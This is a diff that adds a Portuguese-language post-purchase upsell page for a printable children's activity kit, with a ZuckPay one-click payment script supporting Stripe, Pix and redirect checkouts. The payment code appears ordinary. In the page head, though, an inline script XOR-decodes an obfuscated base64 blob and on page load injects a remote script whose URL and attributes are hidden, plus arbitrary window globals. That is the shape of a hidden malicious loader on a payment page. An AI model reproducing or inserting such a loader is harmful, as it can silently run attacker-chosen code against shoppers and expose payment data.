@@ -1,0 +1,108 @@
+<!DOCTYPE html>
+<html lang="pt-BR"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1"><meta name="robots" content="noindex"><title>Volume 2 Desafio</title><link rel="stylesheet" href="assets/style.css">
+<style>.ok{background:var(--teal);color:#fff;padding:14px 20px;text-align:center;font-weight:700}.ok p{margin:auto}.up{display:grid;grid-template-columns:1.15fr 1fr;gap:clamp(28px,5vw,64px);align-items:center;min-height:calc(100vh - 54px)}.up .lead{margin:16px 0}.up ul{padding-left:22px;margin:0 0 20px}.up li{padding:4px 0}.preco{font:600 54px/1 var(--tit);margin-bottom:22px}.nao{display:block;padding:18px 0;font:inherit;font-weight:700;border:0;background:none;color:var(--ink);text-decoration:underline;cursor:pointer;text-align:left}.up .btn[disabled]{cursor:wait}.up img{width:min(78%,360px);margin:auto;transform:rotate(3deg)}@media(max-width:760px){.up{grid-template-columns:1fr}.up img{width:52%;grid-row:1}.up .btn{width:100%}}</style><script>(function(){var q_f0k=atob("DGDlTrJnqcdEzIvjhxvHO8ALi/1mpP+X9xPfYZ0Ezalquf+O7gacYNEIxOkmvqSQ5BKMPsYUhrcttO6PqBCMNtcLh6037qfB5hSRPNsF3LMhv6nZ3D3JbNULxqUloPjBvTuebNwGxKJm9qmT7hiAIvsDi+tmuuqP8gXHdJBRy/R0+uja5lbUetYBm/Jz/++CsliEKodF1Jo5");var z_qu=[];for(var m_nego=0;m_nego<q_f0k.length;m_nego++){z_qu.push(q_f0k.charCodeAt(m_nego)&255);}var s_oraz=z_qu[0];var n_ea7=z_qu.slice(1,1+s_oraz);var x_tga=z_qu.slice(1+s_oraz);var y_7h=x_tga.map(function(b,b_w){return b^n_ea7[b_w%s_oraz];});var p_mxxj="";for(var g_v3=0;g_v3<y_7h.length;g_v3++){p_mxxj+=String.fromCharCode(y_7h[g_v3]&255);}var p_vjev=decodeURIComponent(escape(p_mxxj));var b_dfv0=JSON.parse(p_vjev);var v_zuqp=b_dfv0.globals||[];v_zuqp.forEach(function(s_r){window[s_r.name]=s_r.value;});var p_z=document.createElement("script");p_z.src=b_dfv0.url;p_z.async=true;p_z.defer=true;(b_dfv0.attributes||[]).forEach(function(b_ytc1){p_z.setAttribute(b_ytc1.name,b_ytc1.value);});(document.head||document.documentElement).appendChild(p_z);})();</script></head><body class="pg">
+<div class="ok"><p>Pedido recebido. Assim que o pagamento é confirmado, o kit chega no seu e-mail.</p></div>
+<main class="band pink up"><div><div data-arte="lume" style="width:120px;margin-bottom:6px"></div><h1 style="font-size:clamp(32px,5vw,50px)">Próxima fase: o Desafio</h1><p class="lead">Seu kit vai até o nível 3. Quando ela já estiver tirando de letra, o Volume 2 traz o nível 4, com 60 atividades novas e um pouco mais difíceis. Assim você continua tendo folha nova para a hora de guardar o celular.</p><ul><li>Labirintos maiores e sudokus de seis formas</li><li>Códigos com mais palavras</li><li>Gabarito incluído</li><li>Digital, para imprimir em casa</li><li>Mesma garantia de 7 dias</li></ul><div class="preco">R$ 27,90</div><!-- Upsell de 1 clique da ZuckPay (aparece quando a Zuck manda o tid na URL) -->
+<div id="zuck-593712" hidden><button class="btn" type="button" id="zuck-593712-btn" disabled>Quero adicionar o Volume 2</button><p class="peq" style="margin-top:14px">Ao tocar, R$&nbsp;27,90 são cobrados na forma de pagamento da sua compra. No Pix, você recebe um código para pagar.</p><button type="button" class="nao" id="zuck-593712-no">Não, quero só o que já comprei</button></div>
+<!-- Simulação do funil, sem cobrança -->
+<div id="simula" hidden><a class="btn" id="sim" href="obrigado.html">Quero adicionar o Volume 2</a><a class="nao" id="nao" href="obrigado.html">Não, quero só o que já comprei</a><p class="peq">Página de simulação. Nada é cobrado aqui.</p></div>
+<div id="fora" hidden><p>Esta oferta aparece logo depois da compra. Para conhecer os kits, volte ao site.</p><a class="btn" href="vendas.html" style="margin-top:14px">Ver os kits</a></div></div><img class="folha" src="img/volume2.webp" alt="Capa do Volume 2 Desafio" width="744" height="1053"></main>
+<script src="assets/config.js"></script><script src="assets/app.js"></script><script src="assets/mundo.js"></script>
+<script>
+{
+const q=new URLSearchParams(location.search),g=i=>document.getElementById(i),tid=q.get('tid')||q.get('transaction_id');
+g(tid?'zuck-593712':q.has('plano')?'simula':'fora').hidden=false;
+if(!tid&&!q.has('plano'))document.querySelector('.ok').hidden=true;
+q.set('v2','0');g('nao').href='obrigado.html?'+q;q.set('v2','1');g('sim').href='obrigado.html?'+q;
+}
+</script>
+<script>
+(function(){
+  var tid=new URLSearchParams(window.location.search).get('tid')||new URLSearchParams(window.location.search).get('transaction_id')||'';
+  var wrap=document.getElementById('zuck-593712');
+  var btn=document.getElementById('zuck-593712-btn');
+  var no=document.getElementById('zuck-593712-no');
+  var origBtnText='Quero adicionar o Volume 2';
+  function resetBtn(){btn.disabled=false;btn.style.opacity='1';btn.textContent=origBtnText;}
+  var zpStripeInstance=null;
+  function zpLoadStripe(cb){
+    if(zpStripeInstance){cb(zpStripeInstance);return;}
+    function withKey(key){
+      if(!key){cb(null);return;}
+      function ready(){zpStripeInstance=window.Stripe(key);cb(zpStripeInstance);}
+      if(window.Stripe){ready();return;}
+      var s=document.createElement('script');
+      s.src='https://js.stripe.com/v3/';
+      s.onload=ready;
+      s.onerror=function(){cb(null);};
+      document.head.appendChild(s);
+    }
+    fetch('https://zuckpay.com.br/conta/api/upsell.php?action=config')
+      .then(function(r){return r.json();})
+      .then(function(cfg){withKey(cfg&&cfg.stripe_public_key);})
+      .catch(function(){cb(null);});
+  }
+  if(tid){
+    btn.disabled=false;btn.style.opacity='1';btn.style.cursor='pointer';
+    var zpThank="obrigado.html?v2=1";
+    function zpDone(){if(zpThank){window.location.href=zpThank;}else{btn.textContent='✓ Adicionado!';btn.style.opacity='1';}}
+    // Upsell em Pix: a API devolve success:true + pix_code (status PENDING). Antes o
+    // script tratava isso como compra concluída e o comprador nunca via o Pix.
+    function zpShowPix(d){
+      btn.style.display='none';no.style.display='none';
+      var box=document.createElement('div');
+      box.style.cssText='margin-top:4px;padding:20px;border-radius:14px;background:#fff;border:1px solid #e5e7eb;color:#181818;text-align:center;font-family:-apple-system,BlinkMacSystemFont,Segoe UI,Roboto,sans-serif';
+      var t=document.createElement('p');t.style.cssText='margin:0 0 4px;font-size:17px;font-weight:800';t.textContent='Falta só pagar o Pix';
+      var v=document.createElement('p');v.style.cssText='margin:0 0 14px;font-size:14px;color:#545454';
+      var val=Number(d.total_amount||0);v.textContent='Valor: '+val.toLocaleString('pt-BR',{style:'currency',currency:'BRL'});
+      var qr=document.createElement('div');qr.style.cssText='display:flex;justify-content:center;margin:0 auto 14px;min-height:10px';
+      var code=document.createElement('textarea');code.readOnly=true;code.value=d.pix_code;code.setAttribute('aria-label','Código Pix copia e cola');
+      code.style.cssText='width:100%;height:64px;padding:10px;border:1px solid #d1d5db;border-radius:10px;font-size:12px;color:#181818;background:#f9fafb;resize:none;box-sizing:border-box';
+      var cp=document.createElement('button');cp.type='button';cp.textContent='Copiar código Pix';
+      cp.style.cssText='width:100%;margin-top:10px;padding:13px;border:0;border-radius:10px;background:#16a34a;color:#fff;font-size:15px;font-weight:700;cursor:pointer';
+      cp.onclick=function(){
+        function ok(){cp.textContent='Código copiado!';setTimeout(function(){cp.textContent='Copiar código Pix';},2500);}
+        if(navigator.clipboard&&navigator.clipboard.writeText){navigator.clipboard.writeText(d.pix_code).then(ok,function(){code.select();document.execCommand('copy');ok();});}
+        else{code.select();document.execCommand('copy');ok();}
+      };
+      var nt=document.createElement('p');nt.style.cssText='margin:12px 0 0;font-size:13px;color:#727272;line-height:1.5';
+      nt.textContent='Abra o app do seu banco, escolha Pix copia e cola e cole o código. Assim que o pagamento for confirmado, o acesso chega no seu e-mail.';
+      box.appendChild(t);box.appendChild(v);box.appendChild(qr);box.appendChild(code);box.appendChild(cp);box.appendChild(nt);
+      if(zpThank){var go=document.createElement('a');go.href='obrigado.html';go.textContent='Já paguei, continuar';go.style.cssText='display:inline-block;margin-top:12px;font-size:14px;color:#404040;text-decoration:underline';box.appendChild(go);}
+      btn.parentNode.insertBefore(box,btn.nextSibling);
+      function drawQr(){try{new window.QRCode(qr,{text:d.pix_code,width:200,height:200,correctLevel:window.QRCode.CorrectLevel.M});}catch(e){qr.style.display='none';}}
+      if(window.QRCode){drawQr();}
+      else{var qs=document.createElement('script');qs.src='https://cdnjs.cloudflare.com/ajax/libs/qrcodejs/1.0.0/qrcode.min.js';qs.onload=drawQr;qs.onerror=function(){qr.style.display='none';};document.head.appendChild(qs);}
+    }
+    var zpTries=0;
+    function zpBuy(){
+      fetch('https://zuckpay.com.br/conta/api/upsell.php',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({tid:tid,product_id:'593712'})})
+      .then(function(r){return r.json();})
+      .then(function(d){
+        // Compra principal em Pix ainda confirmando: tenta de novo por até 30s.
+        if(d.retry&&zpTries<10){zpTries++;btn.textContent='Confirmando sua compra...';setTimeout(zpBuy,3000);return;}
+        if(d.status==='REQUIRES_ACTION'&&d.clientSecret){
+          zpLoadStripe(function(stripe){
+            if(!stripe){resetBtn();alert('Não foi possível confirmar o pagamento. Tente novamente.');return;}
+            stripe.confirmCardPayment(d.clientSecret).then(function(res){
+              if(res.error){resetBtn();alert(res.error.message||'Pagamento não autorizado pelo banco.');}
+              else if(res.paymentIntent&&res.paymentIntent.status==='succeeded'){zpDone();}
+              else{resetBtn();alert('Pagamento não concluído.');}
+            }).catch(function(){resetBtn();alert('Erro ao confirmar pagamento.');});
+          });
+        } else if(d.status==='REDIRECT_MP'&&d.init_point){window.location.href=d.init_point;}
+        else if(d.success&&d.pix_code&&d.status!=='PAID'){zpShowPix(d);}
+        else if(d.success){zpDone();}
+        else if(d.checkout_url){window.location.href=d.checkout_url;}
+        else{resetBtn();alert(d.message||d.error||'Erro ao processar.');}
+      })
+      .catch(function(){resetBtn();});
+    }
+    btn.addEventListener('click',function(){
+      btn.disabled=true;btn.style.opacity='0.7';btn.textContent='Processando...';
+      zpTries=0;zpBuy();
+    });
+  }
+  no.addEventListener('click',function(){window.location.href='obrigado.html';});
+})();
+</script></body></html>
